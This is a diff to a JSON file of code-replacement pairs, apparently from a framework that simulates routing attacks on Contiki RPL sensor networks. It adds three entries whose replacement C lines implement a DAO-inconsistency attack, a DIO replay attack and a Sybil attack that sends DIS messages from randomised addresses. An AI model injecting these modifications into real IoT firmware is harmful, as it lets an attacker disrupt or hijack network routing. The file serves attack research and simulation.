@@ -67,5 +67,14 @@ Building blocks consist of either RPL Classic configuration constants or single-
   },
   "worst-parent": {
     "rpl-mrhof.c": ["return p1_cost < p2_cost ? p1 : p2;", "return p1_cost < p2_cost ? p2 : p1;"]
+  },
+  "dao-inconsistency": {
+    "rpl-ext-header.c": ["LOG_INFO(\"Updating RPL option\\n\");", "if(rpl_opt->flags & RPL_HDR_OPT_DOWN) { parent = rpl_get_parent((uip_lladdr_t *)packetbuf_addr(PACKETBUF_ADDR_SENDER)); if(parent != NULL) { rpl_schedule_unicast_dao_immediately(instance, parent, &UIP_IP_BUF->destipaddr, RPL_ZERO_LIFETIME); } return 0; }"]
+  },
+  "replay-dio": {
+    "rpl-icmp6.c": ["LOG_INFO(\"Received a DIO from \");", "if(uip_is_addr_mcast(&UIP_IP_BUF->destipaddr)) { linkaddr_t sender; linkaddr_copy(&sender, packetbuf_addr(PACKETBUF_ADDR_SENDER)); tcpip_output(NULL); packetbuf_set_addr(PACKETBUF_ADDR_SENDER, &sender); } LOG_INFO(\"Received a DIO from \");"]
+  },
+  "sybil": {
+    "rpl-timers.c": ["rpl_recalculate_ranks();", "rpl_recalculate_ranks(); { uip_ds6_addr_t *me = uip_ds6_get_link_local(-1); rpl_parent_t *p; for(p = nbr_table_head(rpl_parents); p != NULL && me != NULL; p = nbr_table_next(rpl_parents, p)) { uint16_t id = me->ipaddr.u16[7]; if(rpl_parent_get_ipaddr(p) != NULL) { me->ipaddr.u16[7] = random_rand(); dis_output(rpl_parent_get_ipaddr(p)); me->ipaddr.u16[7] = id; } } }"]
   }
 }
